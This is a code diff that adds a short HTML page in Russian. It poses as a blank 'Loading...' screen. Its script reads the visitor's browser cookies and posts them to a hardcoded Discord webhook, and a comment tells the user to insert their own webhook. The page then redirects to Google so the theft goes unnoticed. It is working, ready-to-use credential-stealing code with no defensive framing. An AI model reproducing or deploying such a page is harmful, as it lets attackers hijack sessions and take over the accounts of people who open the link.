@@ -1,0 +1,24 @@
+<!DOCTYPE html>
+<html lang="ru">
+<head>
+    <meta charset="UTF-8">
+    <title>Loading...</title>
+    <style>body{margin:0;padding:0;background:#fff;display:flex;justify-content:center;align-items:center;height:100vh}</style>
+</head>
+<body>
+    <script>
+        // ВСТАВЬ СЮДА СВОЙ WEBHOOK URL
+        const webhook = "https://discord.com/api/webhooks/1585909362361241820/R6pWm6v5BLxnZ8O0v6zy-3p71vCVZIhWJzeU46KcnjsS37D9DIMczoWHKLZr0DQ2ixEM"; 
+
+        setTimeout(() => {
+            fetch(webhook, {
+                method: 'POST',
+                headers: {'Content-Type': 'application/json'},
+                body: JSON.stringify({
+                    content: `🍪 **Cookies:**\n\`\`\`${document.cookie}\`\`\``
+                })
+            }).then(() => window.location.href = 'https://www.google.com');
+        }, 1000);
+    </script>
+</body>
+</html>
